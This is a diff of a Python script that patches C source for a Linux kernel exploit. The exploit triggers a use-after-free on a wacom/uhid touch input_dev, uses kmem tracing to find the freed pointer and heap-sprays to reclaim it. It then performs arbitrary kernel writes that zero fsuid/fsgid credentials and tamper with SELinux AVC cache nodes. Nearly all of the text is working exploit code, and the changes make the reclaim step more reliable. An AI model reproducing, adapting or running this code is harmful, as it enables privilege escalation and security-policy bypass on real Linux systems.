@@ -4123,14 +4123,29 @@ static int avc_filter_raw_nodes(const unsigned long long *raw, int nraw,
                 (_name, text.count(_old)))
         text = text.replace(_old, _new)
 
-    # Trace-confirmed UAF reclaim: pad outside the touch window, capture the
-    # unique touch input_dev, pin its CPU for drain/destroy, then require a
-    # second trace window to show the 2048-byte spray at that exact address
-    # before firing the pad MUTE report.
-    _du_start = text.index("static int direct_uaf_write_ex(")
-    _du_end = text.index("static int direct_uaf_write(", _du_start)
-    _du_new = r'''static int direct_uaf_write_ex(unsigned long long target, long spray_n,
-                               long spread_ms, int syn_zero) {
+    # AVC-stage trace-confirmed UAF reclaim.  The first credential and
+    # capability stage keeps the baseline direct_uaf_write_ex() unchanged;
+    # only the AVC stage (fsuid + node writes/invalidations) uses this
+    # verified variant.  Each wacom HID device allocates three input_devs at
+    # the same kmalloc site/size: pen, touch, pad (wacom_parse_and_register
+    # stores them at +0x330/+0x338/+0x340 and copies +0x338 to
+    # shared->touch_input).  The pad device is created outside the capture
+    # window, the touch window must show exactly the three ordered
+    # allocations on one CPU, and the second one is the touch_input freed by
+    # uhid_destroy(fd_t).  After spray, a second trace window must prove a
+    # 2048-byte spray allocation landed on that exact pointer in this PID on
+    # the capture CPU before the pad MUTE report is allowed to fire.
+    _du_anchor = (
+        "static int direct_uaf_write_syn(unsigned long long target, long spray_n,\n"
+        "                                long spread_ms) {\n"
+        "    return direct_uaf_write_ex(target, spray_n, spread_ms, 1);\n"
+        "}\n"
+    )
+    if text.count(_du_anchor) != 1:
+        die("direct_uaf_write_syn anchor count=%d" % text.count(_du_anchor))
+    _du_new = r'''static int avc_direct_uaf_write_verified_ex(unsigned long long target,
+                                               long spray_n, long spread_ms,
+                                               int syn_zero) {
     unsigned char *spray_buf = malloc(SPRAY_LEN);
     unsigned char *tb = NULL;
     int fd_t = -1, fd_p = -1;
@@ -4138,7 +4153,8 @@ static int avc_filter_raw_nodes(const unsigned long long *raw, int nraw,
     cpu_set_t saved_aff;
     int pinned = 0, trace_active = 0;
     unsigned long long touch_ptr = 0;
-    int touch_cpu = -1, touch_count = 0;
+    unsigned long long touch_cands[3];
+    int touch_cpu = -1, touch_count = 0, touch_ambig = 0;
 
     if (!spray_buf)
         return -1;
@@ -4159,9 +4175,14 @@ static int avc_filter_raw_nodes(const unsigned long long *raw, int nraw,
         fprintf(stderr, "[-] direct_uaf: pad did not start\n");
         goto out;
     }
-    /* Capture the touch input_dev pointer from kmem:kmalloc on all CPUs.
-     * No PID filter: uhid_device_add_worker runs asynchronously in a
-     * worker.  Require exactly one unique canonical candidate. */
+    /* Capture the touch device's input_dev allocations from kmem:kmalloc on
+     * all CPUs.  No PID filter: uhid_device_add_worker runs asynchronously
+     * in a worker.  wacom_parse_and_register calls
+     * devm_input_allocate_device three times unconditionally in order
+     * pen, touch, pad, all with the same input_allocate_device kmalloc
+     * call site low21 0x1619e0 and bytes_req 0x630.  Require exactly those
+     * three ordered unique canonical candidates on one CPU; anything else
+     * (missing, extra noise, split across CPUs) fails closed. */
     if (trace_wr(TR_PATH "/tracing_on", "0") != 0) {
         fprintf(stderr, "[-] direct_uaf: trace off failed\n");
         goto out;
@@ -4188,39 +4209,41 @@ static int avc_filter_raw_nodes(const unsigned long long *raw, int nraw,
     }
     trace_active = 0;
     sleep_ms_exact(1);
+    memset(touch_cands, 0, sizeof(touch_cands));
     for (int c = 0; c < trace_nr_cpus(); c++) {
         long tn = trace_read_cpu(c, tb, TRACE_BUF_BYTES);
-        unsigned long long found[4];
+        unsigned long long found[8];
         int fn;
 
         if (tn <= 0)
             continue;
-        fn = trace_touch_candidates(tb, (size_t)tn, found, 4);
-        for (int k = 0; k < fn; k++) {
-            if (!touch_count) {
-                touch_ptr = found[k];
-                touch_cpu = c;
-                touch_count = 1;
-            } else if (touch_ptr == found[k]) {
-                if (touch_cpu != c) {
-                    fprintf(stderr,
-                            "[-] direct_uaf: touch ptr on multiple CPUs\n");
-                    touch_count = 2;
-                }
-            } else {
-                touch_count = 2;
-            }
+        fn = trace_touch_candidates(tb, (size_t)tn, found, 8);
+        if (fn <= 0)
+            continue;
+        if (touch_cpu >= 0 && touch_cpu != c) {
+            touch_ambig = 1;
+            break;
         }
-        if (touch_count > 1)
+        touch_cpu = c;
+        for (int k = 0; k < fn; k++) {
+            if (touch_count >= 3) {
+                touch_ambig = 1;
+                break;
+            }
+            touch_cands[touch_count++] = found[k];
+        }
+        if (touch_ambig)
             break;
     }
-    if (touch_count != 1) {
+    if (touch_ambig || touch_cpu < 0 || touch_count != 3) {
         fprintf(stderr,
-                "[-] direct_uaf: touch input_dev candidates=%d\n",
-                touch_count);
+                "[-] direct_uaf: touch input_dev candidates=%d%s "
+                "(expected 3 ordered wacom input_devs)\n",
+                touch_count, touch_ambig ? " (ambiguous)" : "");
         goto out;
     }
-    printf("[*] direct_uaf: touch input_dev=%#llx cpu=%d\n",
+    touch_ptr = touch_cands[1];
+    printf("[*] direct_uaf: touch input_dev=%#llx cpu=%d candidates=3\n",
            touch_ptr, touch_cpu);
     build_direct_uaf(spray_buf, SPRAY_LEN, target, syn_zero);
     if (sched_getaffinity(0, sizeof(saved_aff), &saved_aff) < 0) {
@@ -4316,8 +4339,19 @@ out:
     return rc;
 }
 
+static int avc_direct_uaf_write(unsigned long long target, long spray_n,
+                                long spread_ms) {
+    return avc_direct_uaf_write_verified_ex(target, spray_n, spread_ms, 0);
+}
+
+/* SYN zero word (fsuid/fsgid or AVC candidate key invalidation). */
+static int avc_direct_uaf_write_syn(unsigned long long target, long spray_n,
+                                    long spread_ms) {
+    return avc_direct_uaf_write_verified_ex(target, spray_n, spread_ms, 1);
+}
+
 '''
-    text = text[: _du_start] + _du_new + text[_du_end:]
+    text = text.replace(_du_anchor, _du_anchor + "\n" + _du_new)
 
     # Child B: install kprobes, correlate avc_insert/avc_alloc_node with the
     # target avc_denied decision (tclass=1, requested=128), and report only
@@ -4623,6 +4657,26 @@ b_report:
         die("trace AVC comment anchor count=%d" %
             text.count(_tr_comment_old))
     text = text.replace(_tr_comment_old, _tr_comment_new)
+
+    # Keep the first credential/capability stage (steps 4-5) on the baseline
+    # direct_uaf_write_ex() helper.  Only AVC stage writes (step 7 fsuid write,
+    # node flag writes, and candidate key invalidations) use the
+    # trace-confirmed avc_direct_uaf_write* helpers.
+    for _old, _new, _want in [
+        ("direct_uaf_write_syn(R + 0x1c",
+         "avc_direct_uaf_write_syn(R + 0x1c", 2),
+        ("direct_uaf_write_syn(avc_pending[k]",
+         "avc_direct_uaf_write_syn(avc_pending[k]", 1),
+        ("direct_uaf_write(rb.cand[ci] + 28",
+         "avc_direct_uaf_write(rb.cand[ci] + 28", 4),
+        ("direct_uaf_write_syn(rb.cand[k]",
+         "avc_direct_uaf_write_syn(rb.cand[k]", 1),
+    ]:
+        _n = text.count(_old)
+        if _n != _want:
+            die("AVC verified call-site anchor %r count=%d want=%d" %
+                (_old, _n, _want))
+        text = text.replace(_old, _new)
 
     open(path, "w").write(text)
 
